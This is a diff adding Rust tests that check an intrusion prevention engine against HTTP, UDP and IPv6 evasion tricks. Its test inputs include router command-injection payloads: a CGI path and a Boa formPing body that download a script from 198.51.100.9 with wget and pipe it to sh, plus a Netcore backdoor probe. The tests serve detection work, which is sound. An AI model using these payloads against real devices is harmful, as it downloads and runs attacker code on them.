@@ -196,3 +196,140 @@ fn ordinary_requests_pass_without_an_alert() {
         (false, 0)
     );
 }
+
+/// Web servers read all of these: nginx, Node and the CGI server of Python did.
+#[test]
+fn an_odd_form_of_a_request_does_not_hide_the_attack() {
+    let mut lab = lab();
+    let mut check = |name: &str, request: &[u8]| {
+        assert!(lab.tcp(OUTSIDE, (INSIDE, 80), request).0, "not found: {name}");
+    };
+    let line = get("/cgi-bin/;cd+/tmp;wget+http://198.51.100.9/a.sh;sh+a.sh", "");
+    for blanks in [10, 4090, 5000, 9000] {
+        check(
+            "empty lines first",
+            &[&b"\r\n".repeat(blanks / 2), &line[..]].concat(),
+        );
+    }
+    let text = String::from_utf8(line).unwrap();
+    for scheme in ["x", "ws", "a+b.c-d"] {
+        check(
+            "another scheme",
+            text.replacen(" /", &format!(" {scheme}://r/"), 1).as_bytes(),
+        );
+    }
+    let body = "target_addr=%3bwget+http%3a%2f%2f198.51.100.9%2fb+-O+-%7csh&waninf=1";
+    let n = body.len();
+    for lengths in [
+        format!("Content-Length: {n}\r\nContent-Length: 0"),
+        format!("Content-Length: 0\r\nContent-Length: {n}"),
+        format!("Content-Length: {n};"),
+        format!("Content-Length: {n},{n}"),
+        format!("Content-Length: +{n}"),
+        format!("Content-Length: {n}\r\nTransfer-Encoding: chunked"),
+    ] {
+        let head = format!(
+            "POST /boaform/admin/formPing HTTP/1.1\r\nHost: a\r\nContent-Type: {FORM}\r\n{lengths}\r\n\r\n"
+        );
+        check(&lengths, format!("{head}{body}").as_bytes());
+    }
+    for size in [format!("{n:x}"), format!("0x{n:x}"), format!("{n:x} ;a=b")] {
+        let head = format!("POST /boaform/admin/formPing HTTP/1.1\r\nHost: a\r\nContent-Type: {FORM}\r\nTransfer-Encoding: chunked\r\n\r\n");
+        check(&size, format!("{head}{size}\r\n{body}\r\n0\r\n\r\n").as_bytes());
+    }
+}
+
+#[test]
+fn bytes_behind_a_datagram_do_not_hide_it() {
+    let data = b"AAAAAAAAnetcore\0";
+    let size = (8 + data.len()) as u16;
+    let sum = |p: &[u8]| {
+        let words = [&p[12..], &[0, 17], &size.to_be_bytes()].concat();
+        let mut total: u32 = words
+            .chunks(2)
+            .map(|w| u32::from(w[0]) << 8 | u32::from(w[1]))
+            .sum();
+        while total > 0xffff {
+            total = (total & 0xffff) + (total >> 16);
+        }
+        !(total as u16)
+    };
+    for behind in [0, 1, 2, 7] {
+        for wrong in [0, 1] {
+            let mut rest = size.to_be_bytes().to_vec();
+            rest.extend([0, 0]);
+            let check = sum(&packet(17, (OUTSIDE, 999), (INSIDE, 53413), &rest, data));
+            rest[2..].copy_from_slice(&(check ^ wrong).to_be_bytes());
+            let all = [&data[..], &[9].repeat(behind)].concat();
+            let p = packet(17, (OUTSIDE, 999), (INSIDE, 53413), &rest, &all);
+            assert_eq!(
+                karamazov_ips::packet::intact(&p, false),
+                wrong == 0,
+                "{behind} bytes"
+            );
+            let verdict = engine().packet(&p, false, 1, &mut Vec::new());
+            assert!(behind > 0 || wrong == 1 || verdict != Verdict::Pass);
+        }
+    }
+}
+
+#[test]
+fn many_full_connections_do_not_push_out_a_half_read_request() {
+    let mut engine = engine();
+    let mut alerts = Vec::new();
+    let mut send = |port: u16, at: u32, data: &[u8]| {
+        let mut head = (1001 + at).to_be_bytes().to_vec();
+        head.extend(5001u32.to_be_bytes());
+        head.extend([0x50, ACK, 4, 0, 0, 0, 0, 0]);
+        let p = packet(6, (OUTSIDE, port), (INSIDE, 80), &head, data);
+        let verdict = engine.packet(&p, false, 10, &mut alerts);
+        assert!(engine.held().0 <= 4 << 20);
+        verdict
+    };
+    let body = "target_addr=%3bwget+http%3a%2f%2f198.51.100.9%2fb+-O+-%7csh&waninf=1";
+    let request = post("/boaform/admin/formPing", FORM, body);
+    let (first, last) = request.split_at(request.windows(4).position(|w| w == b"%3bw").unwrap() + 1);
+    assert_eq!(send(1, 0, first), Verdict::Pass);
+    for port in 2..400 {
+        send(port, 0, b"POST / HTTP/1.1\r\n");
+        for i in 0..16 {
+            send(port, 100 + 1400 * i, &[b'x'; 1400]);
+        }
+    }
+    assert_ne!(send(1, first.len() as u32, last), Verdict::Pass);
+}
+
+/// Chunks of blanks made every packet look at the whole body again.
+#[test]
+fn chunks_of_blanks_cost_a_limited_time() {
+    let mut lab = lab();
+    let head = b"POST / HTTP/1.1\r\nHost: a\r\nTransfer-Encoding: chunked\r\n\r\n";
+    let mut time = |chunk: &[u8]| {
+        let data = [&head[..], &chunk.repeat(400_000 / chunk.len())].concat();
+        let start = std::time::Instant::now();
+        lab.tcp(OUTSIDE, (INSIDE, 80), &data);
+        start.elapsed()
+    };
+    let (words, blanks) = (time(b"1\na\n"), time(b"1\n \n"));
+    assert!(blanks < words * 10, "{blanks:?} against {words:?}");
+}
+
+#[test]
+fn many_ipv6_headers_do_not_hide_a_packet() {
+    for headers in [0, 1, 8, 9, 100] {
+        let mut chain = [60, 0, 1, 4, 0, 0, 0, 0].repeat(headers);
+        if let Some(at) = chain.len().checked_sub(8) {
+            chain[at] = 17;
+        }
+        let data = b"AAAAAAAAnetcore\0";
+        chain.extend([3, 231, 0xd0, 0xa5, 0, 8 + data.len() as u8, 0, 0]);
+        chain.extend(data);
+        let mut p = vec![0x60, 0, 0, 0];
+        p.extend((chain.len() as u16).to_be_bytes());
+        p.extend([if headers > 0 { 60 } else { 17 }, 64]);
+        p.extend([7; 32]);
+        p.extend(chain);
+        let found = karamazov_ips::packet::parse(&p).unwrap();
+        assert_eq!((found.dst.port, found.payload), (53413, &data[..]), "{headers}");
+    }
+}
